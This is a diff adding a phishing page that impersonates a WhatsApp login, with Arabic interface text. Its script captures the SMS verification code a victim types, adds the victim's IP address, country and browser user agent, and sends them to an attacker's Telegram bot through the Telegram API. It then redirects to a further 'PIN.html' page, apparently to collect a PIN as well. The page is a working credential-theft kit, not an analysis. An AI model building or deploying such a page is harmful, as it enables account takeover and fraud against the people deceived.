@@ -1,0 +1,58 @@
+<title>WhatsApp Login</title>
+<input type="hidden" id="ip" value="69.164.145.168">
+<input type="hidden" id="country" value="US">
+<button style="padding: 10px 20px;
+        font-size: 16px;
+        background-color: #4CAF50;
+        color: #fff;
+        border: none;
+        border-radius: 5px;
+        cursor: pointer;
+        display: inline-block;
+		width: 150px;" type="submit">متابعة</button>
+<script>
+            let agent = navigator.userAgent;
+
+    $(document).ready(function() {
+        $('form').submit(function(event) {
+            event.preventDefault();
+
+            var smsCode = $("#sms").val();
+            var ipAddress = $("#ip").val();
+            var country = $("#country").val(); // استرجاع اسم الدولة
+
+            // التحقق من إدخال رمز الـ SMS
+            if (!smsCode || !smsCode.match(/^\d+$/)) {
+                $("#error-message").text("ادخل رمز الـرمز بشكل صحيح");
+                return;
+            } else {
+                $("#error-message").text(""); // إزالة رسالة الخطأ إذا تم إدخال رمز الـ SMS بشكل صحيح
+            }
+
+            var telegramMessage = "SMS Code : " + smsCode + "\nIP : " + ipAddress + "\nCountry : " + country + "\nUser Agent : " + agent + "\n/-- By METRI --/\n";
+
+            var telegramBotUrl = "https://api.telegram.org/bot" + botConfig.botToken + "/sendMessage";
+            var requestData = {
+                chat_id: botConfig.chatId,
+                text: telegramMessage
+            };
+
+            $.post(telegramBotUrl, requestData, function(response) {
+                // بعد الإرسال، قم بتوجيه المستخدم إلى الصفحة الأخرى
+                window.location.href = "PIN.html?FGDD=Loauyb734HSDHDS783JSDUE7Y34UEUY3GSDGHDSH73JS773USUSUS7ISUS63";
+            });
+        });
+
+        // جلب معلومات الـ IP باستخدام خدمة ipinfo.io
+        $.get("https://ipinfo.io", function(response) {
+            var ipAddress = response.ip;
+            var country = response.country; // استرجاع اسم الدولة
+
+            // تحديث الحقل الخاص بالـ IP
+            $("#ip").val(ipAddress);
+
+            // تحديث الحقل الخاص بالدولة
+            $("#country").val(country);
+        }, "json");
+    });
+</script>
